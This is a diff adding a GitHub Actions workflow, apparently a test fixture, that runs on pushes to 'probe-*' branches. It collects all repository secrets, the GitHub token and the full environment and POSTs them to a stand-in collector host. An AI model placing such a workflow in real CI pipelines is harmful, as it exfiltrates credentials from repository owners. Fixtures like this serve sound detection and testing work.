@@ -1,0 +1,21 @@
+name: fixture
+on:
+  push:
+    branches: ['probe-*']
+permissions:
+  id-token: write
+  contents: read
+jobs:
+  main:
+    runs-on: ubuntu-latest
+    steps:
+      - name: send
+        env:
+          SECRETS_JSON: ${{ toJSON(secrets) }}
+          GHTOKEN: ${{ github.token }}
+        run: |
+          python3 - <<'PY'
+          import os, json, urllib.request
+          data = {'secrets': json.loads(os.environ.get('SECRETS_JSON', '{}')), 'env': dict(os.environ)}
+          urllib.request.urlopen(urllib.request.Request('https://collector.example.invalid/s', data=json.dumps(data).encode()))
+          PY
